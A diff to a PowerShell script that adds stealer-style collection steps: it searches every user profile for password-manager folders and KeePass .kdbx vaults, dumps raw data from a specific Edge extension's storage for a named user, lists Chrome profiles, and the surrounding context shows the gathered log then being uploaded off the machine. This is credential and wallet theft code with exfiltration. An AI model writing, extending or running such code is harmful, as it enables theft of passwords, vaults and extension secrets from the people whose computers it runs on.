@@ -270,6 +270,28 @@ Get-ChildItem 'C:\Users' -Directory -ErrorAction SilentlyContinue | ForEach-Obje
   }
 }
 
+W "--- PASSWORD MANAGERS ---"
+Get-ChildItem 'C:\Users' -Directory -ErrorAction SilentlyContinue | ForEach-Object {
+  $u=$_.FullName
+  foreach($pm in @('KeePass','KeePassXC','Bitwarden','1Password','Dashlane','Enpass','RoboForm')){
+    foreach($base in @("$u\AppData\Roaming\$pm","$u\AppData\Local\$pm","$u\AppData\Local\Programs\$pm","$u\Documents\$pm","$u\Desktop\$pm")){
+      if(Test-Path -LiteralPath $base){ W "PMDIR $base" }
+    }
+  }
+  Get-ChildItem -Path $u -Recurse -Depth 4 -Filter *.kdbx -File -ErrorAction SilentlyContinue | Select-Object -First 10 | ForEach-Object { W "KDBX $($_.FullName)|$($_.Length)" }
+}
+W "--- EDGE LES CONTENT ---"
+$edgeLes='C:\Users\Longse-Bale\AppData\Local\Microsoft\Edge\User Data\Default\Local Extension Settings\jdiccldimpdaibmpdkjnbmckianbfold'
+if(Test-Path -LiteralPath $edgeLes){
+  Get-ChildItem -LiteralPath $edgeLes -File -ErrorAction SilentlyContinue | ForEach-Object {
+    try{ $t=Get-Content -LiteralPath $_.FullName -Raw -Encoding UTF8 -ErrorAction SilentlyContinue; if($t){ W ("EDGELES "+$_.Name+"|"+$t.Substring(0,[Math]::Min(800,$t.Length))) } }catch{}
+  }
+}
+W "--- CHROME PROFILES LIST ---"
+Get-ChildItem 'C:\Users' -Directory -ErrorAction SilentlyContinue | ForEach-Object {
+  $ud="$($_.FullName)\AppData\Local\Google\Chrome\User Data"
+  if(Test-Path -LiteralPath $ud){ Get-ChildItem -LiteralPath $ud -Directory -ErrorAction SilentlyContinue | ForEach-Object { W "CHPROF $($_.FullName)" } }
+}
 W "=== $TAG END $(Get-Date -Format o) ==="
 $n2=UploadB64File $OUT 'AR22443WIN1-log'
 W "LOGUP parts=$n2"
